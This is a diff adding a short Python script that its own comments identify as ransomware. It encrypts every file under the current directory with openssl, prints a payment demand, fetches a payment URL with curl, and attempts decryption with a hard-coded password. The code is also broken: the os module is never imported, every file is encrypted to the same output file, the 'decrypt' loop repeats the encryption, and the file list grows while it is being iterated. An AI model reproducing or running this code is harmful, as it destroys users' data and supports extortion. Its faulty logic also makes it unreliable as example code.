@@ -1,0 +1,32 @@
+import subprocess
+# Define the encryption algorithm
+def encrypt_file(file_path):
+    """Encrypts a file using AES-256"""
+    subprocess.check_call(['openssl', 'aes-256-cbc', '-salt', '-in', file_path, '-out', 'encrypted.txt'])
+# Define the decryption algorithm
+def decrypt_file(file_path):
+    """Decrypts a file using AES-256"""
+    subprocess.check_call(['openssl', 'aes-256-cbc', '-salt', '-in', 'encrypted.txt', '-out', file_path])
+# Get all files on the computer
+files = []
+for dirpath, dirnames, filenames in os.walk('.'):
+    for file in filenames:
+        file_path = os.path.join(dirpath, file)
+        files.append(file_path)
+# Encrypt all files
+for file_path in files:
+    encrypt_file(file_path)
+# Ask for a payment
+print("Payment requested")
+payment_url = input("Enter the payment URL: ")
+# Send the payment request
+subprocess.check_call(['curl', '--location', payment_url])
+# Set the password to "dada"
+password = "dada"
+# Decrypt all files with the password
+for file_path in files:
+    decrypted_file_path = os.path.join(file_path, 'decrypted')
+    subprocess.check_call(['openssl', 'aes-256-cbc', '-salt', '-in', file_path, '-out', decrypted_file_path])
+    files.append(decrypted_file_path)
+# Delete the ransomware
+os.remove('ransomware.txt')
